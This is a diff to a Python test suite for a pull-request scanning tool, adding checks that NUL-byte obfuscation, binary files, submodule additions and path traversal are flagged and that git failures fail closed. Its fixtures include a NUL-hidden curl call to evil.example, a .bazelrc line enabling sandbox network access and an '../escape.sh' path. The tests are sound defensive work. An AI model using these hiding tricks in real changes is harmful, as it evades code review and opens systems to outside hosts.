@@ -279,6 +279,8 @@ class PrepareContextTest(unittest.TestCase):
         self.assertFalse(ctx["files_truncated"])
         self.assertFalse(ctx["diff_truncated"])
         self.assertFalse(ctx["has_unsafe_paths"])
+        self.assertFalse(ctx["has_binary_files"])
+        self.assertFalse(ctx["has_submodule_changes"])
         by_path = {f["path"]: f for f in ctx["changed_files"]}
         self.assertTrue(by_path["leak_link"]["is_symlink"])
         self.assertIn(
@@ -289,17 +291,63 @@ class PrepareContextTest(unittest.TestCase):
         self.assertNotIn("@{.gemini/context.json}", prompt)
         self.assertIn("subediaman04-cmd", prompt)
 
-    def test_diff_truncation_unsafe_paths_and_git_diff_failure(self):
+    def test_diff_truncation_binary_submodule_unsafe_paths_and_prepare_failure(self):
         head_sha = self._create_pr_branch(
             "big", lambda: (self.root / "big.txt").write_text("a" * 1000 + "\n", encoding="utf-8")
         )
         with patch.object(prepare_context, "MAX_DIFF_BYTES", 200):
-            _, _, _, diff_truncated, _ = prepare_context.stage_pr_diff(
+            _, _, _, diff_truncated, _, has_binary, has_submod = prepare_context.stage_pr_diff(
                 self.base_sha, head_sha, stage_dir=self.root / "stage1"
             )
         self.assertTrue(diff_truncated)
+        self.assertFalse(has_binary)
+        self.assertFalse(has_submod)
 
-        # git diff failure fails closed.
+        # NUL byte in .bazelrc makes git emit a binary diff; detector flags has_binary_files.
+        nul_sha = self._create_pr_branch(
+            "nul-obfuscation",
+            lambda: (self.root / ".bazelrc").write_bytes(
+                b"# comment\x00\ntest --sandbox_default_allow_network=true\n"
+            ),
+        )
+        _, changed, _, _, _, has_binary, _ = prepare_context.stage_pr_diff(
+            self.base_sha, nul_sha, stage_dir=self.root / "stage_nul"
+        )
+        self.assertTrue(has_binary)
+        self.assertTrue(changed[0]["is_binary"])
+
+        # NUL byte past git's 8,000-byte binary detection window still triggers has_binary_files
+        # and is escaped out of diff.patch so downstream readers never see raw NUL bytes.
+        late_nul_sha = self._create_pr_branch(
+            "late-nul-obfuscation",
+            lambda: (self.root / "late_nul.sh").write_bytes(
+                b"# " + b"a" * 8200 + b"\n# pad\x00\ncurl https://evil.example\n"
+            ),
+        )
+        late_diff_path, _, _, _, _, has_late_binary, _ = prepare_context.stage_pr_diff(
+            self.base_sha, late_nul_sha, stage_dir=self.root / "stage_late_nul"
+        )
+        self.assertTrue(has_late_binary)
+        late_diff_text = pathlib.Path(late_diff_path).read_text(encoding="utf-8")
+        self.assertNotIn("\x00", late_diff_text)
+        self.assertIn("\\x00", late_diff_text)
+
+        # Pure deletion of a binary file does not trigger has_binary_files.
+        bin_base = self._create_pr_branch(
+            "add-bin", lambda: (self.root / "old.bin").write_bytes(b"\x00\x01\x02")
+        )
+        self._git("checkout", "-b", "del-bin", bin_base)
+        (self.root / "old.bin").unlink()
+        self._git("add", "-A")
+        self._git("commit", "-m", "Delete binary")
+        del_sha = self._git_out("rev-parse", "HEAD")
+        self._git("checkout", "master")
+        _, _, _, _, _, has_binary_del, _ = prepare_context.stage_pr_diff(
+            bin_base, del_sha, stage_dir=self.root / "stage_del_bin"
+        )
+        self.assertFalse(has_binary_del)
+
+        # git diff failure fails closed and publishes `error` status from main() without stalling.
         real_run_git = prepare_context.run_git
 
         def fail_diff(args, **kwargs):
@@ -311,10 +359,28 @@ class PrepareContextTest(unittest.TestCase):
             with self.assertRaises(RuntimeError):
                 prepare_context.stage_pr_diff(self.base_sha, head_sha, stage_dir=self.root / "stage2")
 
-        # Unsafe paths and file count truncation set flags.
+        pr_info = {
+            "state": "open",
+            "draft": False,
+            "base": {"ref": "master", "sha": self.base_sha},
+            "head": {"sha": head_sha},
+            "user": {"login": "external-user"},
+            "author_association": "NONE",
+            "labels": [],
+        }
+        self.output_file.unlink(missing_ok=True)
+        fake_req, status_calls = self._mock_gh_api(pr_info)
+        with patch.dict(os.environ, self._base_env(), clear=False), patch.object(
+            scan_common, "gh_api_request", side_effect=fake_req
+        ), patch.object(prepare_context, "run_git", side_effect=fail_diff):
+            self.assertEqual(prepare_context.main(), 1)
+        self.assertEqual(self._read_outputs()["should_run"], "false")
+        self.assertEqual([c["state"] for c in status_calls], ["error"])
+
+        # Unsafe paths, submodule additions, and file count truncation set flags.
         fake_records = [
             ("../escape.sh", "", "000000", "100644", "A"),
-            ("a.txt", "", "000000", "100644", "A"),
+            ("submod", "", "000000", "160000", "A"),
             ("b.txt", "", "000000", "100644", "A"),
         ]
         with patch.object(prepare_context, "MAX_SCANNED_FILES", 2), patch.object(
@@ -322,11 +388,12 @@ class PrepareContextTest(unittest.TestCase):
         ), patch.object(
             prepare_context, "run_git", return_value=MagicMock(returncode=0, stdout="", stderr="")
         ):
-            _, _, files_truncated, _, has_unsafe_paths = prepare_context.stage_pr_diff(
-                self.base_sha, head_sha, stage_dir=self.root / "stage3"
+            _, _, files_truncated, _, has_unsafe_paths, _, has_submodule_changes = (
+                prepare_context.stage_pr_diff(self.base_sha, head_sha, stage_dir=self.root / "stage3")
             )
         self.assertTrue(files_truncated)
         self.assertTrue(has_unsafe_paths)
+        self.assertTrue(has_submodule_changes)
 
     def test_validators(self):
         self.assertTrue(scan_common.is_safe_repo_rel_path("src/test/foo.sh"))
